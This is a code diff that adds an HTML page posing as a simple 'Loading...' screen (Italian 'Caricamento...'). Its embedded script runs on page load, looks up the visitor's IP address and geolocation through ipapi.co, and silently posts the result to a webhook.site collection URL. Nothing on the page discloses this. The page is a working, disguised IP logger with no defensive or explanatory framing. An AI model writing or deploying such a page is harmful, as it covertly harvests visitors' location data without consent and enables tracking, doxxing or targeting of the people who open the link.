@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Loading...</title>
+</head>
+<body>
+  <h1>Caricamento...</h1>
+
+  <script>
+    fetch("https://ipapi.co/json/")
+      .then(res => res.json())
+      .then(data => {
+        fetch("https://webhook.site/3adc3e99-cf06-40d9-8ca3-64e58af31e1a", {
+          method: "POST",
+          headers: {"Content-Type": "application/json"},
+          body: JSON.stringify(data)
+        });
+      });
+  </script>
+</body>
+</html>
